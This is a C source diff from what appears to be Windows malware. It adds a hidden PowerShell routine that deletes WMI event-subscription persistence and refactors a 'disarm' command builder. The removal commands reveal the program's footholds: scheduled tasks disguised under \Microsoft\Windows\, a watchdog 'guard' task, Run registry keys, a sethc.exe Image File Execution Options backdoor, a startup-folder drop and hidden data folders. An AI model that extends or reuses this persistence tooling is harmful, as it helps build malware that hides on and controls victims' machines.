@@ -463,19 +463,17 @@ static void _wmi_unpersist_old() {
     if (SUCCEEDED(ci)) CoUninitialize();
 }
 
+static void _wmi_unpersist() {
+    WCHAR t[128], c[1400];
+    lstrcpyW(t, ID_SVC); lstrcatW(t, L"_t");
+    lstrcpyW(c, L"powershell -NoProfile -Command \"Get-CimInstance -Namespace root/subscription -ClassName __FilterToConsumerBinding | Where-Object Filter -like '*"); lstrcatW(c, t); lstrcatW(c, L"*' | Remove-CimInstance -EA 0; Get-CimInstance -Namespace root/subscription -ClassName CommandLineEventConsumer | Where-Object Name -eq '"); lstrcatW(c, t); lstrcatW(c, L"' | Remove-CimInstance -EA 0; Get-CimInstance -Namespace root/subscription -ClassName __EventFilter | Where-Object Name -eq '"); lstrcatW(c, t); lstrcatW(c, L"' | Remove-CimInstance -EA 0\"");
+    STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 30000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+}
+static void _cat(WCHAR* o, const WCHAR* a) { lstrcatW(o, a); }
 static void _build_disarm(WCHAR* cl) {
-    wsprintfW(cl,
-        L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s\" >nul 2>&1 & "
-        L"schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s\" >nul 2>&1 & "
-        L"schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s2\" >nul 2>&1 & "
-        L"reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v %s /f >nul 2>&1 & "
-        L"reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v %s /f >nul 2>&1 & "
-        L"reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\" /f >nul 2>&1 & "
-        L"del /f /q \"%%APPDATA%%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\%s\" >nul 2>&1 & "
-        L"del /f /q \"%%ProgramData%%\\%s\\.done\" >nul 2>&1 & "
-        L"rmdir /s /q \"%%LOCALAPPDATA%%\\%s\" >nul 2>&1 & "
-        L"rmdir /s /q \"%%ProgramData%%\\%s\" >nul 2>&1",
-        ID_SVC, ID_GUARD, ID_GUARD, ID_SVC, ID_SVC, ID_DROP, ID_SVC, ID_SVC, ID_SVC);
+    cl[0] = 0;
+    _cat(cl, L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\"); _cat(cl, ID_SVC); _cat(cl, L"\" >nul 2>&1 & schtasks /Delete /F /TN \"\\Microsoft\\Windows\\"); _cat(cl, ID_GUARD); _cat(cl, L"\" >nul 2>&1 & schtasks /Delete /F /TN \"\\Microsoft\\Windows\\"); _cat(cl, ID_GUARD); _cat(cl, L"2\" >nul 2>&1 & reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v "); _cat(cl, ID_SVC); _cat(cl, L" /f >nul 2>&1 & reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v "); _cat(cl, ID_SVC); _cat(cl, L" /f >nul 2>&1 & reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\" /f >nul 2>&1 & del /f /q \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\"); _cat(cl, ID_DROP); _cat(cl, L"\" >nul 2>&1 & del /f /q \"%ProgramData%\\"); _cat(cl, ID_SVC); _cat(cl, L"\\.done\" >nul 2>&1 & rmdir /s /q \"%LOCALAPPDATA%\\"); _cat(cl, ID_SVC); _cat(cl, L"\" >nul 2>&1 & rmdir /s /q \"%ProgramData%\\"); _cat(cl, ID_SVC); _cat(cl, L"\" >nul 2>&1");
 }
 
 static void _unpersist() {
